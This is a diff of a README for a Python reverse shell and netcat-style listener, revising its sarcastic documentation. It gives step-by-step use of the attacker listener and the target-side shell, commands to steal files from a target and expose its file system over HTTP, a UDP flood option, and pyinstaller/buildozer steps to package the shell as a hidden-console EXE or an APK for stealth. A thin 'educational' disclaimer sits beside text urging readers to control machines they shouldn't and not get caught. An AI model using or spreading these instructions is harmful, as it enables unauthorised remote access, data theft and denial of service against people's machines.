@@ -1,4 +1,4 @@
-# NetCut & Reverse Shell – oh look, another reverse shell
+# NetCut & Reverse Shell
 
 <p align="center">
   <img src="https://img.shields.io/badge/NETCUT--REVERSE_SHELL-REMOTE%20ACCESS%20TOOL-FF4D4D?style=for-the-badge&logo=python&logoColor=white&labelColor=1a1a2e">
@@ -6,42 +6,56 @@
 
 ---
 
-## ⚠️ The usual warning (yawn)
+## Welcome To The Circus
+
+Another reverse shell. I know. You're shocked.  
+Built for "educational" purposes. That's the story. We're sticking to it.
+
+You're here because you want to control things you shouldn't. I'm here because I needed a hobby. Let's not pretend otherwise.
+
+---
+
+## The Disclaimer (You Know The Drill)
 
 **Educational use only.** Your own lab, authorised tests, or "learning".  
 Using this on someone else's computer without permission is illegal. Shocking, I know.  
-You're responsible, not me. I'm just the idiot who wrote the code.
+You're responsible, not me. I'm just the idiot who wrote the code.  
+I'm not your lawyer. I'm not your alibi. I'm not even sure I'm a real person at this point.
 
 ---
 
-## What is it? (as if you couldn't guess)
+## What's In The Box
 
-A Python reverse shell + netcat‑wannabe listener.  
-Run `netcat.py` on your machine, `reverce_shell.py` on the target (yes, I know it's misspelled – deal with it), and get remote shell access. Revolutionary, right?
+Python reverse shell. Netcat wannabe. Chaos.
 
-Also includes:
-- File download from target (groundbreaking)
-- HTTP server on target (because why not)
-- UDP flood simulation (for when you want to pretend you're a hacker)
-- Port scanner (so original)
-- Local command execution (wow)
+Run `netcat.py` on your machine. Run `reverce_shell.py` on the target.  
+(Yes, it's misspelled. No, I don't care. It's a feature at this point.)
 
-Works on Windows, Linux, Android. Even on a toaster if it runs Python.
+**Features That Definitely Exist:**
+
+- **Remote shell** – because typing commands on someone else's computer is fun
+- **File download** – like stealing candy from a baby, but more digital
+- **HTTP server** – because 2003 called and wants its tool back
+- **UDP flood** – for when you want to pretend you're in a movie
+- **Port scanner** – so original
+- **Local execution** – because you'll forget which terminal you're in
+
+Works on Windows, Linux, Android. Maybe on a toaster if you try hard enough.
 
 ---
 
-## How it works (brace yourself for complexity)
+## How This Beautiful Disaster Works
 
 ```
 Attacker (netcat.py) ◄── reverse connection ──► Target (reverce_shell.py)
 ```
 
-You start the listener. Target runs the reverse shell. Target connects back. You type commands, they run on target, output comes to you.  
-It's not magic. It's just sockets. Calm down.
+Start listener. Target runs shell. Target connects back. You type commands. They run on target. Output comes back.  
+It's not rocket science. It's sockets. Boring, reliable, old-school sockets.
 
 ---
 
-## Getting started (try not to mess it up)
+## Getting It Running (Without Crying)
 
 ```bash
 git clone https://github.com/omer-devil/netcut-and-reverce_shell.git
@@ -49,348 +63,226 @@ cd netcut-and-reverce_shell
 # no external deps – just Python standard library, because I'm not a monster
 ```
 
-### 1. Start listener (attacker machine)
+### Step 1: Start The Listener (Attacker)
 
 ```bash
 python netcat.py
 ```
-Default port 4444. You'll see `[+] Waiting for incoming connections...`  
-Go grab a coffee. Or cry. Your choice.
+Default port: 4444. You'll see `[+] Waiting for incoming connections...`  
+Now go do something else. This will take a while.
 
-### 2. Run reverse shell (target machine)
+### Step 2: Run The Shell (Target)
 
 ```bash
 python reverce_shell.py
 ```
 It'll connect back. You'll see `reverse_shell>` prompt.  
-Congratulations, you're now a script kiddie.
-
-Now type commands on the attacker side. They execute on the target.  
-Try not to break anything you don't own.
+Congratulations. You're now a script kiddie.
 
 ---
 
-## NetCat standalone tools (because why not)
+## NetCat Standalone Tools
 
-You can use `netcat.py` by itself for a few things. Because one tool wasn't enough.
+Because one tool wasn't enough.
 
-| Command | What it does (badly) | Example |
-|---------|----------------------|---------|
+| Command | What It Does | Example |
+|---------|--------------|---------|
 | `-d <url>` | Download file from URL | `python netcat.py -d https://example.com/file.pdf` |
-| `-s <ip>` | Port scan (very creative) | `python netcat.py -s 192.168.1.1` |
-| `--udp-flood <ip1,ip2>` | UDP flood (educational, sure) | `python netcat.py --udp-flood 192.168.1.100` |
-| `-l <port>` | Start listener (the actual useful thing) | `python netcat.py -l 55555` |
-| `-ss <folder>` | Start HTTP server (because 2003 called) | `python netcat.py -ss ./shared` |
+| `-s <ip>` | Port scan (creative, I know) | `python netcat.py -s 192.168.1.1` |
+| `--udp-flood <ip>` | UDP flood (educational) | `python netcat.py --udp-flood 192.168.1.100` |
+| `-l <port>` | Start listener | `python netcat.py -l 55555` |
+| `-ss <folder>` | HTTP server | `python netcat.py -ss ./shared` |
 
-During UDP flood, you can use `list`, `kill <target>`, `exit`.  
-Don't pretend you're in a movie.
+During UDP flood: `list`, `kill <target>`, `exit`.  
+Don't act like you're in a movie.
 
 ---
 
-## Commands inside reverse shell (the part you'll actually read)
+## Commands Inside The Shell (The Real Fun)
 
-Once connected, these work at the `reverse_shell>` prompt.  
-I'll even explain them. You're welcome.
+Once connected, these work at the `reverse_shell>` prompt.
 
-### Command overview (because reading is hard)
-
-| Command | Description | Example |
+| Command | What It Does | Example |
 |:--------|:------------|:--------|
-| `l-host` | Execute command on local host (attacker) | `l-host ls` |
-| `download` | Steal... I mean, download file from target | `download video.mp4` |
-| `server` | Start HTTP server on target (for browser access) | `server 127.0.0.1:468` |
-| `target-ip` | Show target IP (revolutionary) | `target-ip` |
-| `output_save` | Enable/disable output saving (for the paranoid) | `output_save True` |
-| `help` | Show this help message (if you're lost) | `help` |
+| `l-host` | Run command on your machine | `l-host ls` |
+| `download` | Steal files from target | `download video.mp4` |
+| `server` | Start HTTP server on target | `server 127.0.0.1:468` |
+| `target-ip` | Show target IP | `target-ip` |
+| `output_save` | Save command output | `output_save True` |
+| `help` | Show this message | `help` |
 
 ---
 
-### 1. `l-host` - Local Host Execution
+### `l-host` – Local Host Execution
 
-Execute commands on your local machine without sending to target.  
-Because sometimes you forget which terminal you're in.
+Run commands on your own machine.  
+Because you'll forget which terminal you're in.
 
 **Syntax:**
 ```
 l-host <command>
 ```
 
-**Examples:**
+**Example:**
 ```bash
 reverse_shell> l-host pwd
 /home/attacker/Desktop
-# Oh look, you're still on your own machine. Surprise.
-
-reverse_shell> l-host ls -la
-total 24
-drwxr-xr-x  2 user user 4096 Jan 28 14:32 .
-drwxr-xr-x 10 user user 4096 Jan 28 14:30 ..
--rw-r--r--  1 user user  123 Jan 28 14:32 netcat.py
-
-reverse_shell> l-host ipconfig
-Windows IP Configuration
-Ethernet adapter Ethernet0:
-   IPv4 Address: 192.168.1.100
-# Yes, that's YOUR IP. Not the target's. Read the command next time.
+# Surprise. You're still on your own machine.
 ```
-
-**Use Cases (if you need them):**
-- Check local files while pretending to hack someone
-- Run local tools without disconnecting (groundbreaking)
-- Compare local and remote environments (for the overachievers)
 
 ---
 
-### 2. `download` - File Download
+### `download` – File Download
 
-Download files from the target machine to your local machine.  
-It's like theft, but educational.
+Steal... I mean, download files from target.
 
 **Syntax:**
 ```
 download <filename>
 ```
 
-**Examples:**
+**Example:**
 ```bash
 reverse_shell> download video.mp4
 [+] Downloading video.mp4...
 [+] File size: 15.2 MB
 [+] Download complete: video.mp4 saved to ./downloads/
 # Hope it's not something you'll regret.
-
-reverse_shell> download music.mp3
-[+] Downloading music.mp3...
-[+] File size: 3.4 MB
-[+] Download complete: music.mp3 saved to ./downloads/
-# Pirate much?
-
-reverse_shell> download report.pdf
-[+] Downloading report.pdf...
-[+] File size: 245 KB
-[+] Download complete: report.pdf saved to ./downloads/
-# Boring. But hey, it's your crime.
 ```
 
-**Supported File Types:**
-- Videos (.mp4, .avi, .mkv) – for your "research"
-- Music (.mp3, .wav, .flac) – for your mixtape
-- Documents (.pdf, .docx, .txt) – for blackmail material
-- Images (.jpg, .png, .gif) – memes, probably
-- Archives (.zip, .rar, .tar) – because why not
-- Apps (.apk, .exe, .deb) – go ahead, infect yourself
-
-**Notes:**
-- Files are saved to a `downloads` folder (creative, I know)
-- Large files may take time (patience, grasshopper)
-- Progress indicator shows download status (fancy)
+**Supported Files:** Videos, music, documents, images, archives, apps – basically everything.
 
 ---
 
-### 3. `server` - HTTP Server
+### `server` – HTTP Server
 
-Start an HTTP server on the target machine so you can browse their files like a creep.
+Start HTTP server on target. Browse their files like a creep.
 
 **Syntax:**
 ```
 server <IP:PORT>
 ```
 
-**Examples:**
+**Example:**
 ```bash
-reverse_shell> server 127.0.0.1:55555
-[+] HTTP Server started on 127.0.0.1:55555
-[+] Serving files from current directory
-[+] Access at: http://127.0.0.1:55555
-# On the target's machine. Not yours. Read carefully.
-
 reverse_shell> server 0.0.0.0:8080
 [+] HTTP Server started on 0.0.0.0:8080
-[+] Serving files from current directory
 [+] Access at: http://<target-ip>:8080
-# Now open that in YOUR browser. Magic.
 ```
 
-**Browser Access (so 1990s):**
-```
-http://127.0.0.1:55555
-─────────────────────────────────
-Directory listing:
-Documents/
-Downloads/
-config.json
-data.txt
-Pictures/
-# Ooh, embarrassing vacation photos.
-```
-
-**Important Notes (read them or cry later):**
-- Only recommended on the same network (unless you like pain)
-- Use `0.0.0.0` to bind to all interfaces (if you hate security)
-- Access via browser using target's IP address (duh)
-- Server runs in background thread (fancy)
-- Press Ctrl+C to stop the server (or just pull the plug)
+**Notes:** Use `0.0.0.0` to bind all interfaces. Press Ctrl+C to stop.  
+Don't get caught.
 
 ---
 
-### 4. `target-ip` - Show Target IP
+### `target-ip` – Show Target IP
 
-Display the IP address of the target machine.  
 Because you forgot. Again.
 
 **Syntax:**
 ```
-target-ip [help]
+target-ip
 ```
 
-**Examples:**
+**Example:**
 ```bash
 reverse_shell> target-ip
 [+] Target IP Address: 192.168.1.105
-# There. Write it down this time.
-
-reverse_shell> target-ip help
-[+] target-ip: Shows the target machine's IP address
-[+] Usage: target-ip
-[+] Optional: target-ip help (shows this message)
-# You needed help for this? Really?
 ```
-
-**Use Cases (if you're still confused):**
-- Verify target connection (is it even alive?)
-- Use IP for HTTP server access (see above)
-- Network troubleshooting (blame the network)
 
 ---
 
-### 5. `output_save` - Save Command Output
+### `output_save` – Save Command Output
 
-Enable or disable saving command outputs to a file.  
-For when you want to remember your failures.
+Save outputs. For when you want to remember your failures.
 
 **Syntax:**
 ```
-output_save <True|False>
+output_save True
+output_save False
 ```
 
-**Examples:**
+**Example:**
 ```bash
-# Start saving output
 reverse_shell> output_save True
 [+] Output saving enabled
-[+] Output will be saved to: command_output.txt
 # Now every mistake is documented. Forever.
-
-# Stop saving output
-reverse_shell> output_save False
-[+] Output saving disabled
-# Back to living in denial.
 ```
-
-**Output File Format (thrilling):**
-```
-=== Command Output: 2024-01-28 14:32:15 ===
-Command: ls -la
-Output:
-total 24
-drwxr-xr-x 2 user user 4096 Jan 28 14:32 .
-drwxr-xr-x 3 user user 4096 Jan 28 14:30 ..
--rw-r--r-- 1 user user  123 Jan 28 14:32 file.txt
-
-=== End of Output ===
-# Riveting stuff.
-```
-
-**Use Cases (if you're boring):**
-- Log all commands for later review (so you can cringe)
-- Save command results for reporting (to impress your boss)
-- Debug and troubleshooting (blame the code)
-- Session recording (for the FBI)
 
 ---
 
-### 6. `help` - Command Help
+### `help` – Command Help
 
-Display the complete help message with all available commands.  
 Because you clearly didn't read this README.
 
-**Syntax:**
 ```
-help
-```
-
-**Example Output (look at the pretty box):**
-```
-               ╔═══════════════════════════════════════════════════════════════╗
-               ║                    NETCUT & REVERSE SHELL                     ║
-               ║                         HELP MENU                             ║
-               ╠═══════════════════════════════════════════════════════════════╣
-               ║                                                               ║
-               ║  l-host <command>     : Execute command on local host         ║
-               ║  Example: l-host ls                                           ║
-               ║                                                               ║
-               ║  download <file>      : Download file from target             ║
-               ║  Example: download video.mp4                                  ║
-               ║                                                               ║
-               ║  server <IP:PORT>     : Start HTTP server on target           ║
-               ║  Example: server 127.0.0.1:55555                              ║
-               ║  Note: Only recommended on same network                       ║
-               ║                                                               ║
-               ║  target-ip            : Show target IP address                ║
-               ║  Example: target-ip                                           ║
-               ║                                                               ║
-               ║  output_save <T/F>    : Enable/disable output saving          ║
-               ║  Example: output_save True                                    ║
-               ║                                                               ║
-               ║  help                 : Show this help message                ║
-               ║                                                               ║
-               ╚═══════════════════════════════════════════════════════════════╝
-# Yes, I spent time making that box. You're welcome.
+╔═══════════════════════════════════════════════════════════════╗
+║                    NETCUT & REVERSE SHELL                     ║
+║                         HELP MENU                             ║
+╠═══════════════════════════════════════════════════════════════╣
+║  l-host <command>     : Execute command on local host         ║
+║  download <file>      : Download file from target             ║
+║  server <IP:PORT>     : Start HTTP server on target           ║
+║  target-ip            : Show target IP address                ║
+║  output_save <T/F>    : Enable/disable output saving          ║
+║  help                 : Show this help message                ║
+╚═══════════════════════════════════════════════════════════════╝
 ```
 
 ---
 
-## Converting to EXE or APK (because Python isn't "stealthy" enough)
+## Converting To EXE Or APK (Because Python Isn't Stealthy)
 
-### To .exe (Windows)
+### Windows (.exe)
 
 ```bash
 pip install pyinstaller
 pyinstaller --onefile --noconsole reverce_shell.py
-# Output in dist/reverce_shell.exe
-# Now you can pretend it's a real program.
 ```
 
-### To .apk (Android)
+### Android (.apk)
 
 ```bash
 pip install buildozer
 buildozer init
-# edit buildozer.spec (set title, package.name, requirements=python3)
+# edit buildozer.spec
 buildozer android debug
-# Output in bin/*.apk
-# Congratulations, you now have a "system update" app that's totally legit.
 ```
 
 ---
 
-## One more legal thing (because lawyers exist)
+## The Dark Trio
 
-You are allowed: authorised pentests, your own lab, "learning" (wink wink).  
-You are not allowed: hacking random people, illegal stuff, being a jerk.
+| Project | Link |
+|---------|------|
+| **SpecterPanel** | [GitHub](https://github.com/omerKkemal/oh-tool-v2) |
+| **PhantomGate** | [GitHub](https://github.com/omerKkemal/PhontomGate) |
+| **PhontomGate GUI** | [GitHub](https://github.com/omerKkemal/flet-apps/tree/main/PhontomGate) |
 
-No warranty. This code comes with zero guarantees. If it sets your computer on fire, that's your problem.  
-I'm not responsible for your bad decisions. You're an adult. Act like one.
+---
+
+## Legal Stuff (Because Lawyers)
+
+Allowed: Authorised pentests, your own lab, learning.  
+Not allowed: Random people, illegal stuff, being a jerk.
+
+No warranty. Use at your own risk.  
+I'm not responsible for your bad decisions.
 
 ---
 
 ## Author
 
-Omer Kemal – security researcher with a sarcasm problem.  
-[GitHub repo](https://github.com/omer-devil/netcut-and-reverce_shell)
+**Omer Kemal** – security researcher, developer, caffeine addict.
+
+- [GitHub](https://github.com/omer-devil/netcut-and-reverce_shell)
 
 ---
 
 <p align="center">
-  <sub>© 2023 – for learning, not for being a jerk. Seriously, don't be a jerk.</sub>
+  <sub>© 2023 – for learning, not for being a jerk.</sub>
+  <br>
+  <sub>Built with caffeine. Powered by curiosity. Sustained by spite.</sub>
+  <br>
+  <sub>No refunds. No regrets. No sleep.</sub>
 </p>
